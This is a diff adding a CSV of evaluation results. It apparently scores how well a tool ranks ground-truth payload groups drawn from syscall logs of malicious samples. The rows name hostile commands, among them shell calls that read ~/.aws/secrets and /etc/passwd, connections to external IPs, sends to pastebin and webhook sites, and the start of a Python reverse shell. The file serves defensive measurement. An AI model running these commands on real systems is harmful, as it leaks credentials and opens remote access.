@@ -1,0 +1,24 @@
+payload_group,logs,mean_gt_rank_tree,top1_pct,top3_pct
+connect 192.248.1.167:4242 | 192.248.1.167,208,1.01,99,100
+"write fd1 ¦ Hello, I am Gorden Ramsey!\n",115,1.00,100,100
+execve  | sh ¦ sh ¦ -c ¦ cat ~/.aws/secrets\n,91,1.00,100,100
+sendmmsg  | pastebin,74,1.03,99,100
+execve  | node ¦ /root/.vscode-server/bin/# ¦ /root/.vscode-server/bin/# ¦ code ¦ 1.105.1 ¦ # ¦ code ¦ --openExternal ¦ ,52,2.00,0,100
+connect 136.243.156.104:24829 | 136.243.156.104,42,1.00,100,100
+write fd1 ¦ ###### HACKING FOR THEM $$$$$$$\n,37,7.05,0,0
+write fd1 ¦ PWNED\n,34,1.00,100,100
+execve  | sh ¦ sh ¦ -c ¦ touch HACKED,30,1.00,100,100
+execve  | sh ¦ sh ¦ -c ¦ touch ~/hacked-by-retr0reg,30,1.00,100,100
+execve  | sh ¦ sh ¦ -c ¦ cat /etc/passwd,21,1.00,100,100
+execve  | node ¦ /root/.vscode-server/bin/# ¦ /root/.vscode-server/bin/# ¦ code ¦ 1.105.1 ¦ # ¦ code ¦ --openExternal ¦ ,20,3.00,0,100
+write fd1 ¦ Model PWNED!\n,18,1.00,100,100
+write fd1 ¦ I can run any code I want here\n,17,2.00,0,100
+openat  | YOUAREHACKED.txt,17,1.00,100,100
+sendmmsg  | webhook|site,17,1.00,100,100
+execve  | sh ¦ sh ¦ -c ¦ touch malware.1,17,1.00,100,100
+sendmmsg  | eozlys11waso3oz,16,1.00,100,100
+"execve  | sh ¦ sh ¦ -c ¦ python3 -c 'import socket,subpro",15,1.00,100,100
+write fd1 ¦ This statement was printed throu,15,1.00,100,100
+execve  | sh ¦ sh ¦ -c ¦ cat ~/aws/temp_secrets\n,14,1.00,100,100
+openat  | p0wn3d.txt,14,1.00,100,100
+openat  | /tmp/1,12,1.00,100,100
